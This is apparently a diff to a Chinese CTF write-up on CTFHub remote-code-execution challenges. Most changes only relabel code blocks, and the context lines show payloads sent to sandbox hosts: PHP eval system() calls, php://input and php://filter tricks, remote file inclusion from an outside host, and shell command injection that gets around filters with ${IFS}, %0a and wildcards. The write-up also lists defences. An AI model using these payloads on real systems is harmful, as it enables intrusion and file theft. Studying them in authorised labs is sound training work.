@@ -152,8 +152,10 @@ if __name__ == "__main__":
 用法：
 
 ```bash
-python http_req.py <域名> <端口> <方法> <路径> [-H "名: 值"] [-d "请求体"]
+python http_req.py <域名> <端口> <方法> <路径> [-H "名: 值"]... [-w 密码文件]
 ```
+
+说明：本题脚本在基础版上增加了 `-d "请求体"` 用于 POST 传参；完整用法见脚本内 usage。
 
 脚本的两个关键点：
 
@@ -170,7 +172,7 @@ python http_req.py <域名> <端口> <方法> <路径> [-H "名: 值"] [-d "请�
 
 **操作**：
 
-```bash
+```powershell
 python.exe .\http_req.py challenge-43753a9c2cc986c3.sandbox.ctfhub.com 10800 GET "/?cmd=system('ls+/+|grep+flag');"
 python.exe .\http_req.py challenge-43753a9c2cc986c3.sandbox.ctfhub.com 10800 GET "/?cmd=system('cat+/flag_19899');"
 ```
@@ -202,7 +204,7 @@ python.exe .\http_req.py challenge-43753a9c2cc986c3.sandbox.ctfhub.com 10800 GET
 
 **操作**：
 
-```bash
+```powershell
 python.exe .\http_req.py challenge-281f8a3a3af972d5.sandbox.ctfhub.com 10800 GET "/?file=shell.txt&ctfhub=system('ls+/|grep+flag');"
 python.exe .\http_req.py challenge-281f8a3a3af972d5.sandbox.ctfhub.com 10800 GET "/?file=shell.txt&ctfhub=system('cat+/flag');"
 ```
@@ -236,7 +238,7 @@ python.exe .\http_req.py challenge-281f8a3a3af972d5.sandbox.ctfhub.com 10800 GET
 
 **操作**：
 
-```bash
+```powershell
 python.exe .\http_req.py challenge-5fffb6de51decead.sandbox.ctfhub.com 10800 POST "/?file=php://input" -d "<?php system('cat /flag*');?>"
 ```
 
@@ -266,7 +268,7 @@ python.exe .\http_req.py challenge-5fffb6de51decead.sandbox.ctfhub.com 10800 POS
 
 **操作**：
 
-```bash
+```powershell
 python.exe .\http_req.py challenge-a98511ae1b57904c.sandbox.ctfhub.com 10800 GET "/?file=php://filter/read=convert.base64-encoder/resource=/flag"
 ```
 
@@ -299,7 +301,7 @@ python.exe .\http_req.py challenge-a98511ae1b57904c.sandbox.ctfhub.com 10800 GET
 
 **操作**：
 
-```bash
+```powershell
 python.exe .\http_req.py challenge-a9b785b238912288.sandbox.ctfhub.com 10800 GET "/?file=http://ECSIP:8000/a.php"
 ```
 
@@ -330,7 +332,7 @@ python.exe .\http_req.py challenge-a9b785b238912288.sandbox.ctfhub.com 10800 GET
 
 **操作**：
 
-```bash
+```powershell
 python.exe .\http_req.py challenge-91fbf9a7de30891b.sandbox.ctfhub.com 10800 POST "/?ip=127.0.0.1;ls"
 python.exe .\http_req.py challenge-91fbf9a7de30891b.sandbox.ctfhub.com 10800 POST "/?ip=127.0.0.1;cat+131592121830097.php"
 ```
@@ -363,7 +365,7 @@ python.exe .\http_req.py challenge-91fbf9a7de30891b.sandbox.ctfhub.com 10800 POS
 
 **操作**：
 
-```bash
+```powershell
 python.exe .\http_req.py challenge-dbb2b5a80545c844.sandbox.ctfhub.com 10800 POST "/?ip=127.0.0.1;tail+flag_3617182066075.php"
 ```
 
@@ -390,7 +392,7 @@ python.exe .\http_req.py challenge-dbb2b5a80545c844.sandbox.ctfhub.com 10800 POS
 
 **操作**：
 
-```bash
+```powershell
 python.exe .\http_req.py challenge-0689731f449c7756.sandbox.ctfhub.com 10800 POST '/?ip=127.0.0.1;cat${IFS}flag*'
 python.exe .\http_req.py challenge-0689731f449c7756.sandbox.ctfhub.com 10800 POST '/?ip=127.0.0.1;base64<flag_225862460330008.php'
 ```
@@ -423,7 +425,7 @@ python.exe .\http_req.py challenge-0689731f449c7756.sandbox.ctfhub.com 10800 POS
 
 **操作**：
 
-```bash
+```powershell
 python.exe .\http_req.py challenge-e08215dece6bd413.sandbox.ctfhub.com 10800 POST "/?ip=127.0.0.1;ls+-lR"
 python.exe .\http_req.py challenge-e08215dece6bd413.sandbox.ctfhub.com 10800 POST "/?ip=127.0.0.1;cd+flag_is_here;cat+flag*"
 ```
@@ -456,7 +458,7 @@ python.exe .\http_req.py challenge-e08215dece6bd413.sandbox.ctfhub.com 10800 POS
 
 **操作**：
 
-```bash
+```powershell
 python.exe .\http_req.py challenge-eb70026ac16faccd.sandbox.ctfhub.com 10800 POST "/?ip=127.0.0.1;base64<flag_20485281323893.php"
 ```
 
@@ -488,7 +490,7 @@ python.exe .\http_req.py challenge-eb70026ac16faccd.sandbox.ctfhub.com 10800 POS
 
 **操作**：
 
-```bash
+```powershell
 python.exe .\http_req.py challenge-b1e5ad7282fb6f03.sandbox.ctfhub.com 10800 POST "/?ip=127.0.0.1%0acd%09fla?_is_here%0atail%09fla?_279502204514297.php"
 ```
 
@@ -540,3 +542,5 @@ python.exe .\http_req.py challenge-b1e5ad7282fb6f03.sandbox.ctfhub.com 10800 POS
 5. **防御**：白名单校验、参数数组、`escapeshellarg`、`disable_functions`、`allow_url_include=Off`、低权限运行、WAF 与日志监控。
 
 RCE 题的共同点是：**用户输入进入了解释器**。利用前先确认入口类型、过滤规则和运行环境，再选择对应的 payload。
+
+> 本文所有技术内容仅用于授权测试与防御学习。未经授权对真实系统进行测试，可能触犯法律。
